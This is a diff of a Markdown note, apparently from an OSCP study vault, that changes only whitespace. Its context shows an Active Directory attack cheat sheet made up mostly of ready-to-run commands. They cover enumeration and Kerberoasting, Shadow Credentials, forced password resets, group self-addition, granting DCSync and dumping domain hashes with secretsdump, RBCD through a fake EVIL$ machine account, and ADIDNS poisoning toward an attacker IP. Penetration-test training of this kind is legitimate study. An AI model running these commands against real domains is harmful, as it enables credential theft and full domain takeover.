@@ -40,6 +40,7 @@ Record domain, DC, DNS, clock difference, account format, authentication type, a
 > **Placeholders used throughout:** `DOMAIN` = `domain.local`, `DC` = DC hostname/IP, `attacker` / `PASS` = your controlled creds, `victim` = the target principal. Swap `-p PASS` for `-H <nthash>` to pass-the-hash.
 
 **NetExec — SMB/LDAP inventory**
+
 ```bash
 nxc smb DC -u attacker -p PASS --users --groups --shares --sessions --loggedon-users
 nxc ldap DC -u attacker -p PASS --bloodhound -c All --dns-server DC   # BloodHound collection over LDAP
@@ -50,16 +51,19 @@ nxc ldap DC -u attacker -p PASS -M maq                                # ms-DS-Ma
 ```
 
 **BloodHound collectors**
+
 ```bash
 # Linux (remote)
 bloodhound-python -u attacker -p PASS -d DOMAIN -dc DC -ns <DC-ip> -c All
 ```
+
 ```powershell
 # Windows (on-host)
 SharpHound.exe -c All --zipfilename loot
 ```
 
 **Impacket — targeted identity collection**
+
 ```bash
 GetADUsers.py -all DOMAIN/attacker:PASS -dc-ip DC
 GetUserSPNs.py DOMAIN/attacker:PASS -dc-ip DC -request          # Kerberoast
@@ -68,6 +72,7 @@ findDelegation.py DOMAIN/attacker:PASS -dc-ip DC                # unconstrained 
 ```
 
 **Manual LDAP (fallback)**
+
 ```bash
 ldapsearch -x -H ldap://DC -D "attacker@DOMAIN" -w PASS -b "dc=domain,dc=local" "(objectClass=user)" sAMAccountName memberOf
 ```
@@ -88,7 +93,9 @@ Use [[OSCP/06-Active-Directory/01-AD-Enumeration|AD enumeration]] and [[OSCP/Ref
 ## ACL abuse — commands by right
 
 ### `GenericWrite` / `GenericAll` on a **user** → Shadow Credentials (preferred, no password reset)
+
 Writes `msDS-KeyCredentialLink`, then PKINIT for a TGT / NT hash. Needs a 2016+ DC with PKINIT (ADCS not required).
+
 ```bash
 # Linux — one-shot (add key, auth, dump NT hash, clean up)
 certipy-ad shadow auto -u attacker@DOMAIN -p PASS -account victim
@@ -96,6 +103,7 @@ certipy-ad shadow auto -u attacker@DOMAIN -p PASS -account victim
 pywhisker.py -d DOMAIN -u attacker -p PASS --target victim --action add
 gettgtpkinit.py -cert-pfx victim.pfx -pfx-pass '' DOMAIN/victim victim.ccache
 ```
+
 ```powershell
 # Windows
 Whisker.exe add /target:victim
@@ -103,10 +111,13 @@ Rubeus.exe asktgt /user:victim /certificate:cert.pfx /password:PFXPASS /getcrede
 ```
 
 ### `GenericWrite` / `GenericAll` on a user → Targeted Kerberoast (set SPN → roast → clear)
+
 Quieter than a password reset when you only need a crackable hash.
+
 ```bash
 targetedKerberoast.py -d DOMAIN -u attacker -p PASS --dc-host DC
 ```
+
 ```powershell
 Set-DomainObject -Identity victim -Set @{serviceprincipalname='fake/SPN'}
 Get-DomainSPNTicket -Identity victim | fl
@@ -114,57 +125,71 @@ Set-DomainObject -Identity victim -Clear serviceprincipalname
 ```
 
 ### `ForceChangePassword` / password write → reset the target
+
 ```bash
 net rpc password victim 'NewP@ssw0rd1' -U 'DOMAIN/attacker%PASS' -S DC
 bloodyAD --host DC -d DOMAIN -u attacker -p PASS set password victim 'NewP@ssw0rd1'
 rpcclient -U 'DOMAIN/attacker%PASS' DC -c 'setuserinfo2 victim 23 NewP@ssw0rd1'
 ```
+
 ```powershell
 Set-DomainUserPassword -Identity victim -AccountPassword (ConvertTo-SecureString 'NewP@ssw0rd1' -AsPlainText -Force)
 ```
 
 ### `AddSelf` / `AddMember` / `WriteMember` on a **group** → join it
+
 ```bash
 bloodyAD --host DC -d DOMAIN -u attacker -p PASS add groupMember 'IT_SUPPORT' attacker
 net rpc group addmem 'IT_SUPPORT' attacker -U 'DOMAIN/attacker%PASS' -S DC
 ```
+
 ```powershell
 Add-DomainGroupMember -Identity 'IT_SUPPORT' -Members attacker
 ```
+
 Then **re-enumerate** — the inherited rights are the point.
 
 ### `WriteDACL` / `WriteOwner` on the **domain** (or a user) → grant yourself DCSync
+
 ```bash
 owneredit.py -action write -new-owner attacker -target victim 'DOMAIN/attacker:PASS'
 dacledit.py -action write -rights DCSync -principal attacker -target-dn 'DC=domain,DC=local' 'DOMAIN/attacker:PASS'
 # then:
 secretsdump.py -just-dc DOMAIN/attacker:PASS@DC
 ```
+
 ```powershell
 Add-DomainObjectAcl -TargetIdentity 'DC=domain,DC=local' -PrincipalIdentity attacker -Rights DCSync
 ```
+
 → see [[OSCP/06-Active-Directory/12-DCSync|DCSync]].
 
 ### Write to Deleted Objects / tombstone → reanimate
+
 ```powershell
 Get-ADObject -Filter 'isDeleted -eq $true -and Name -like "*victim*"' -IncludeDeletedObjects
 Restore-ADObject -Identity <objectGUID>
 ```
+
 Validate the restored account's password and enabled state before relying on it.
 
 ### Machine-account write / `MachineAccountQuota > 0` → RBCD
+
 ```bash
 addcomputer.py -computer-name 'EVIL$' -computer-pass 'Comp123!' -dc-ip DC 'DOMAIN/attacker:PASS'
 rbcd.py -delegate-from 'EVIL$' -delegate-to 'TARGET$' -action write 'DOMAIN/attacker:PASS'
 getST.py -spn 'cifs/target.domain.local' -impersonate Administrator -dc-ip DC 'DOMAIN/EVIL$:Comp123!'
 ```
+
 ```powershell
 New-MachineAccount -MachineAccount EVIL -Password (ConvertTo-SecureString 'Comp123!' -AsPlainText -Force)   # PowerMad
 Set-ADComputer TARGET -PrincipalsAllowedToDelegateToAccount EVIL$
 ```
+
 Then pass-the-ticket the resulting `.ccache` (`export KRB5CCNAME=...`).
 
 ### DNS record write (ADIDNS) → name-resolution redirection
+
 ```bash
 dnstool.py -u 'DOMAIN\attacker' -p PASS -a add -r evil.domain.local -d <attacker-ip> DC   # krbrelayx
 ```
